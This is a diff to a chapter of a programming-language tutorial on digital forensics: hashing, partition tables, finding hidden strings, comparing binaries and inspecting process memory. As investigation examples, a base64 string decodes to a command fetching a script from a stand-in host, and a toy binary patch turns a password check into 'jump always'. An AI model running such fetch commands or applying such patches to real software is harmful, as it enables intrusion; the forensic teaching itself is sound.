@@ -32,6 +32,8 @@
       <li><a href="other_code.html">Programs, other machines, and the sandbox</a></li>
       <li><a href="decimals.html">Decimals: what to expect</a></li>
       <li><a href="comparison.html">Edit next to Python, Elixir and C</a></li>
+      <li><a href="challenges.html">Challenges</a></li>
+      <li><a href="answers.html">Answers to the challenges</a></li>
       <li><a href="what_now.html">What now?</a></li>
     </ol>
     </details>
@@ -60,6 +62,15 @@ print(string_equal(before, after))</code></pre>
 <p>If the hash is still the same at the end, you can show that you didn't change anything. <code>hash_file</code> can also read a whole disk. Use <code>"sha256"</code> or <code>"sha512"</code>. People have learned to make two files with the same <code>"md5"</code> or <code>"sha1"</code>, so those are only for comparing with old lists.</p>
 
 <p class="like"><strong>Python</strong>The same numbers as <code>sha256sum</code> in the shell, and <code>hashlib</code> in Python.</p>
+
+<p><code>hash</code> does the same for a text or a binary that you have already. <code>"crc32"</code> is short and quick. It finds damage, but it's no protection against someone who changes data on purpose:</p>
+
+<pre><code class="edit">print_string(hash("meet at nine", "sha256"))
+print_string(hash("meet at nine", "crc32"))
+print_string(hash("meet at nime", "crc32"))</code></pre>
+<pre class="output"><samp>866c491a9ee327023a9653fa355b9ec0e472b70db5ea8bf7f132e1f4bba888d0
+a9b62aab
+829b7968</samp></pre>
 
 <h2 id="what-is-this-file"><span class="number">15.2</span> What is this file?</h2>
 
@@ -127,7 +138,24 @@ print(string_equal(read_file("found.gif"), picture))</code></pre>
 <pre class="output"><samp>a gif at 1000, 29 bytes
 1</samp></pre>
 
-<p>For a real disk, <code>disk_partitions</code> first tells how it's divided. A length of 0 means that the format doesn't say where it ends.</p>
+<p>A length of 0 means that the format doesn't say where it ends.</p>
+
+<p>A copy of a whole disk starts with a table that says how it's divided. <code>disk_partitions</code> reads it. Here is such a table, made by hand, with two parts:</p>
+
+<pre><code class="edit">def zeros(count) do: bytes_at(allocate(count), count)
+
+# each line: 1 byte "start from this one", 3 old ones, the kind, 3 old ones, the first block, the number of blocks
+first = &lt;&lt;0x80, 0::24, 0x83, 0::24, 2048::32-little, 4096::32-little&gt;&gt;
+second = &lt;&lt;0, 0::24, 0x82, 0::24, 6144::32-little, 1024::32-little&gt;&gt;
+write_file("table.img", zeros(446) &lt;&gt; first &lt;&gt; second &lt;&gt; zeros(32) &lt;&gt; &lt;&lt;0x55, 0xaa&gt;&gt;)
+
+for part in disk_partitions("table.img") do
+  print_string("number #{map_get(part, "number")}: #{map_get(part, "type")}, from byte #{map_get(part, "start")}, #{map_get(part, "length")} bytes")
+end</code></pre>
+<pre class="output"><samp>number 1: linux, from byte 1048576, 2097152 bytes
+number 2: linux swap, from byte 3145728, 524288 bytes</samp></pre>
+
+<p>The places are in bytes, ready for <code>seek</code>, or for <code>map_file(path, start, length)</code>.</p>
 
 <p class="like"><strong>Other languages</strong>This is what <code>binwalk</code>, <code>foremost</code> and PhotoRec do.</p>
 
@@ -157,9 +185,40 @@ for key in range(1, 256) do
 end</code></pre>
 <pre class="output"><samp>key 90: http://bad.example</samp></pre>
 
-<p><code>compare_bytes</code> shows where two versions of a file differ, and <code>bytes_to_base64</code> and <code>bytes_to_hex</code> write bytes as text.</p>
+<p>Another hiding place is base64, which writes any bytes with letters, digits, <code>+</code> and <code>/</code>. It's in every e-mail with a picture, so it's not suspicious by itself. Look at what comes out:</p>
 
-<h2 id="a-computer-that-s-running"><span class="number">15.6</span> A computer that's running</h2>
+<pre><code class="edit">found = "Y3VybCBodHRwOi8vZXhhbXBsZS5jb20veC5zaA=="
+print_string(base64_to_bytes(found))
+
+print_string(bytes_to_base64(&lt;&lt;0, 1, 254, 255&gt;&gt;))
+print_string(bytes_to_hex(&lt;&lt;0, 1, 254, 255&gt;&gt;))</code></pre>
+<pre class="output"><samp>curl http://example.com/x.sh
+AAH+/w==
+0001feff</samp></pre>
+
+<h2 id="what-did-they-change"><span class="number">15.6</span> What did they change?</h2>
+
+<p>You have a program as it should be, and the one from the computer that you're looking at. The hashes differ. <code>compare_bytes</code> tells where:</p>
+
+<pre><code class="edit">write_file("good.bin", &lt;&lt;"start", 0x74, 0x05, "check the password", 0, "end"&gt;&gt;)
+write_file("found.bin", &lt;&lt;"start", 0xeb, 0x05, "check the password", 0, "END"&gt;&gt;)
+
+good = read_file("good.bin")
+found = read_file("found.bin")
+
+for change in compare_bytes(good, found) do
+  offset = map_get(change, "offset")
+  length = map_get(change, "length")
+  was = bytes_to_hex(string_slice(good, offset, length))
+  is = bytes_to_hex(string_slice(found, offset, length))
+  print_string("at #{offset}: #{was} became #{is}")
+end</code></pre>
+<pre class="output"><samp>at 5: 74 became eb
+at 26: 656e64 became 454e44</samp></pre>
+
+<p><code>74</code> and <code>eb</code> are x86 instructions: "jump if equal" became "jump always". Someone made a check that always says yes.</p>
+
+<h2 id="a-computer-that-s-running"><span class="number">15.7</span> A computer that's running</h2>
 
 <p>Some traces are only in memory. These look at the programs that run now:</p>
 
@@ -177,22 +236,34 @@ print_string(read_memory(me, secret, 12))</code></pre>
 <pre class="output"><samp>tcp port 48219: listening
 the password</samp></pre>
 
-<p><code>process_list</code> shows the programs, <code>memory_regions(pid)</code> how one uses its memory, and <code>read_memory</code> copies some of it. Memory that can be written <em>and</em> run, in a program that has no reason for it, is worth a look. Linux shows you your own programs. For those of others you need to be root.</p>
+<p><code>process_list</code> shows the programs, <code>memory_regions(pid)</code> how one uses its memory, and <code>read_memory</code> copies some of it. This program looks at itself:</p>
 
-<h2 id="a-whole-case"><span class="number">15.7</span> A whole case</h2>
+<pre><code class="edit">sizes = %{}
+for region in memory_regions() do
+  rights = map_get(region, "rights")
+  map_set(sizes, rights, map_get(sizes, rights) + map_get(region, "length"))
+end
+print(map_has(sizes, "rw") and map_has(sizes, "rx"))
+print(map_has(sizes, "rwx"))</code></pre>
+<pre class="output"><samp>1
+0</samp></pre>
+
+<p>There's memory to read and write (<code>rw</code>), and memory to run (<code>rx</code>), but none that's both. Edit writes its new code through a second address, so not even a program that rewrites itself needs <code>rwx</code>. Memory that can be written <em>and</em> run, in a program that has no reason for it, is worth a look. Linux shows you your own programs. For those of others you need to be root.</p>
+
+<h2 id="a-whole-case"><span class="number">15.8</span> A whole case</h2>
 
 <p>The package <code>evidence</code> puts this together: a list of all fingerprints, a timeline, and files that aren't what they say. <code>14_evidence.edit</code> in the edit_lang folder uses it on a small case that it makes itself:</p>
 
 <pre class="session"><b>$ </b><code class="sh">edit_lang ~/edit_lang/14_evidence.edit</code>
-<samp>3 files in /tmp/tmp.irteyrSBx7/case
+<samp>3 files in /tmp/tmp.fDlkvlE2GX/case
 not what their name says:
-  /tmp/tmp.irteyrSBx7/case/photos/dog.jpg is really: elf
+  /tmp/tmp.fDlkvlE2GX/case/photos/dog.jpg is really: elf
 the last things that happened (UTC):
-  2026-12-27 07:42:20  changed   /tmp/tmp.irteyrSBx7/case/photos/cat.gif
-  2026-12-27 07:42:20  created   /tmp/tmp.irteyrSBx7/case/photos/dog.jpg
-  2026-12-27 07:42:20  modified  /tmp/tmp.irteyrSBx7/case/photos/dog.jpg
-  2026-12-27 07:42:20  accessed  /tmp/tmp.irteyrSBx7/case/photos/dog.jpg
-  2026-12-27 07:42:20  changed   /tmp/tmp.irteyrSBx7/case/photos/dog.jpg
+  2026-12-27 09:16:21  changed   /tmp/tmp.fDlkvlE2GX/case/photos/cat.gif
+  2026-12-27 09:16:21  created   /tmp/tmp.fDlkvlE2GX/case/photos/dog.jpg
+  2026-12-27 09:16:21  modified  /tmp/tmp.fDlkvlE2GX/case/photos/dog.jpg
+  2026-12-27 09:16:21  accessed  /tmp/tmp.fDlkvlE2GX/case/photos/dog.jpg
+  2026-12-27 09:16:21  changed   /tmp/tmp.fDlkvlE2GX/case/photos/dog.jpg
 changed while we looked: 0
 found a gif of 29 bytes at 512
 the same as cat.gif: 1
@@ -200,7 +271,7 @@ hidden in the program: http://bad.example/</samp></pre>
 
 <p>Give it a folder of your own, and it looks into that. Read the package afterwards: it's about a hundred lines of edit, and <a href="packages.html#writing-a-package">a good start for one of yours</a>.</p>
 
-<h2 id="words-that-are-used-in-reports"><span class="number">15.8</span> Words that are used in reports</h2>
+<h2 id="words-that-are-used-in-reports"><span class="number">15.9</span> Words that are used in reports</h2>
 
 <div class="wide"><table>
 <thead><tr><th>Word</th><th>What it means</th><th>In edit</th></tr></thead>
